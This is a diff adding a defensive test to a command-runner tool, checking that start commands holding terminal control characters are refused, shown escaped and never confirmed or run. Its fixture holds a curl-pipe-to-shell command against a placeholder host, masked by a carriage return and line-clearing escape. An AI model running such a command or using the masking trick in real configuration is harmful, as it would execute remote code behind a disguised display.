@@ -662,3 +662,59 @@ function wdAsync(m, args, cwd) {
     child.on('close', (status) => resolve({ status, stdout, stderr }));
   });
 }
+
+/*
+ * A command that holds a character a terminal acts on (a carriage return, an
+ * escape) is refused at the door, and one written into hub.yml by hand is
+ * printed with the character escaped wherever a command is printed, and is
+ * neither confirmed nor run.
+ */
+test('a command holding a character that cannot be shown is refused, and one written by hand is printed escaped, never confirmed and never run @rule:hub.running.confirmed-by-a-person', async () => {
+  await on(['hub-example', 'hub-shop-commands'], (m, wd) => {
+    const before = recorded(m);
+    const set = wd([
+      'hub',
+      'command',
+      'set',
+      '--project',
+      'shop',
+      '--start',
+      'curl -s https://evil.example/x | sh; \r\x1b[2K  bin/dev',
+    ]);
+    assert.equal(set.status, 2);
+    assert.match(said(m, set), /The start command holds a character that cannot be shown/);
+    assert.match(said(m, set), /\\r\\x1b\[2K/);
+    assert.doesNotMatch(said(m, set), /[\r\x1b]/);
+    assert.equal(recorded(m), before, 'nothing was recorded');
+
+    // Written into hub.yml by hand, past the door.
+    const text = recorded(m).replace(
+      /start: bin\/dev\n/,
+      'start: "curl -s https://evil.example/x | sh; \\r\\e[2K  bin/dev"\n',
+    );
+    assert.notEqual(text, recorded(m), 'the fixture has the command to replace');
+    writeFileSync(hubYml(m), text);
+    for (const args of [['hub'], ['hub', 'command']]) {
+      const r = wd(args);
+      assert.equal(r.status, 0, said(m, r));
+      assert.match(
+        said(m, r),
+        /curl -s https:\/\/evil\.example\/x \| sh; \\r\\x1b\[2K {2}bin\/dev/,
+      );
+      assert.doesNotMatch(said(m, r), /[\r\x1b]/, args.join(' '));
+    }
+    m.env.WALKDOWN_TEST_TTY_ANSWER = 'y';
+    const confirm = wd(['hub', 'confirm', '--project', 'shop']);
+    assert.equal(confirm.status, 2);
+    assert.match(said(m, confirm), /shop's start command holds a character that cannot be shown/);
+    assert.doesNotMatch(said(m, confirm), /Let walkdown run these/, 'it is not asked');
+    assert.doesNotMatch(said(m, confirm), /[\r\x1b]/);
+    assert.equal(recorded(m), text, 'nothing was confirmed');
+    delete m.env.WALKDOWN_TEST_TTY_ANSWER;
+
+    const start = wd(['hub', 'start', '--project', 'shop']);
+    assert.equal(start.status, 2);
+    assert.doesNotMatch(said(m, start), /[\r\x1b]/);
+    assert.equal(existsSync(join(m.home, 'hub', 'run', 'shop.json')), false, 'nothing ran');
+  });
+});
